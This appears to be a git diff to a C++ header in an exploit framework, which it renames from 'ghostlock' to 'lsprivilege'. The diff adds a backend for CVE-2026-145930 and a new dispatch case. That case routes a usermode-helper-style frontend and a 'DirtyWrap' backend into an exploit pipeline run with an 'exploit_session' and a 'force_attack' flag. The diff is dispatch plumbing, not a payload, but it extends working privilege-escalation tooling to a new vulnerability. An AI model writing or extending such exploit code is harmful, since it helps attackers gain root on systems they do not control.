@@ -1,14 +1,15 @@
-#ifndef GHOSTLOCK_ORCHESTRATOR_HPP
-#define GHOSTLOCK_ORCHESTRATOR_HPP
+#ifndef LSPRIVILEGE_ORCHESTRATOR_HPP
+#define LSPRIVILEGE_ORCHESTRATOR_HPP
 
 #include "route/component_catalog.hpp"
 #include "route/pipeline.hpp"
 #include "route/route_policy.hpp"
 #include "session/backend/cve_2026_43499_backend.hpp"
+#include "session/backend/cve_2026_145930_backend.hpp"
 #include "session/exploit_session.hpp"
 #include "session/root_child_frontend.hpp"
 
-namespace ghostlock::runtime {
+namespace lsprivilege::runtime {
     /* NativeOrchestrator (Batch 3/4): validate the component selection outside
      * the sensitive window and dispatch the catalogued combination through
      * direct template calls (no indirect dispatch). The switch enumerates the
@@ -43,11 +44,19 @@ namespace ghostlock::runtime {
                               "dispatch case must match the pipeline's target");
                 return P::run(exploit_session, decoded, debug_dir, force_attack);
             }
+            case DispatchTarget::UmhForward_Cve145930_NoMiddleware: {
+                using P = Pipeline<session::frontend::UmhForwardPolicy,
+                                   session::backend::DirtyWrapPolicy,
+                                   route::NoMiddlewarePolicy>;
+                static_assert(P::target == DispatchTarget::UmhForward_Cve145930_NoMiddleware,
+                              "dispatch case must match the pipeline's target");
+                return P::run(exploit_session, decoded, debug_dir, force_attack);
+            }
             case DispatchTarget::None:
                 return RunResult{.code = RunCode::Rejected};
         }
         return RunResult{.code = RunCode::Rejected};
     }
-} // namespace ghostlock::runtime
+} // namespace lsprivilege::runtime
 
 #endif
